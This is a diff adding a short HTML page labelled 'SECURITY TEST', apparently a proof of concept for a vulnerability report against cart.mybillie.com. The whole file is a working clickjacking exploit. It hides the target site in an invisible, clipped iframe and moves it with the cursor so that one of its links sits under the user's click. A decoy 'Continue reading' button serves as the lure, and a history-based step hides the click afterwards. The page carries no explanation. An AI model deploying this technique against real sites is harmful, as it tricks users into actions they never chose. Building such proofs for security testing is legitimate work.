@@ -1,0 +1,12 @@
+<!doctype html><meta charset=utf-8><title>SECURITY TEST</title>
+<style>body{margin:0;height:850px;font:18px sans-serif;overflow:hidden}main{max-width:600px;margin:120px auto}
+#f{position:absolute;left:-3000px;top:0;width:1200px;height:850px;border:0;opacity:0;z-index:9;clip-path:inset(484px 450px 325px 450px)}</style>
+<main><h2>SECURITY TEST page (mugalatoogin)</h2><p>An ordinary-looking page. Nothing from Billie is visible here.</p><button id=b>Continue reading</button></main>
+<iframe id=f sandbox="allow-scripts allow-same-origin allow-popups allow-popups-to-escape-sandbox"></iframe>
+<script>
+// Keeps one link of the invisible frame under the cursor. ?control=1 skips the history step.
+var control=new URLSearchParams(location.search).get('control')==='1',f=document.getElementById('f');
+document.addEventListener('mousemove',function(e){f.style.left=(e.clientX-600)+'px';f.style.top=(e.clientY-504)+'px'});
+f.onload=function(){f.onload=null;var h=history.length,t=setInterval(function(){if(history.length>h){clearInterval(t);f.style.pointerEvents='none';if(!control)setTimeout(function(){history.back()},500)}},100)};
+f.src='https://cart.mybillie.com/'+'/'+location.host+location.pathname.replace(/[^/]*$/,'')+'p3.html';
+</script>
